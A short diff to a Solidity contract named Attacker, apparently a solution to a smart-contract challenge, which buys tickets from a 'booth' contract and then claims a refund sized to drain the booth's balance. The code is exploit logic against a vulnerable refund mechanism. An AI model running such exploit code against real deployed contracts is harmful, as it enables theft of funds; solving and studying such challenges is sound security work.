@@ -18,7 +18,9 @@ contract Attacker {
         for (uint256 i = 0; i < 3; i++) {
             booth.buy{value: p}(8);
         }
-        booth.refund(24);
+        // the seeded float varies per round, so refund only what the booth can pay out
+        uint256 n = address(booth).balance / p;
+        booth.refund(n > 24 ? 24 : n);
     }
 
     receive() external payable {}
